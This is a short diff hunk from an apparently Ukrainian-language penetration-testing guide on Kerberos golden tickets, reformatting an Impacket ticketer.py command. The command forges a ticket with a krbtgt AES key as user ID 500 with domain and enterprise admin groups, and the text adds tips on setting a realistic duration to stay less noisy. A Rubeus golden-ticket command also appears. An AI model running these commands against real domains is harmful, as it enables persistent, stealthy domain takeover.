@@ -46,8 +46,8 @@ Rubeus.exe golden /aes256:<krbtgt_aes256> /user:<username> /ldap /printcmd /nowr
 From Linux останні версії Impacket також підтримують додавання нових структур PAC і встановлення реалістичного періоду дії:
 ```bash
 python3 ticketer.py -aesKey <krbtgt_aes256> -domain-sid <DOMAIN_SID> -domain <DOMAIN> \
--user-id 500 -groups 512,513,518,519 -duration 10 \
--extra-pac administrator
+  -user-id 500 -groups 512,513,518,519 -duration 10 \
+  -extra-pac administrator
 ```
 - `-duration` вказується в **годинах**. За замовчуванням — **10 років**, що є шумним.
 - `-extra-pac` додає новішу інформацію PAC `UPN_DNS`.
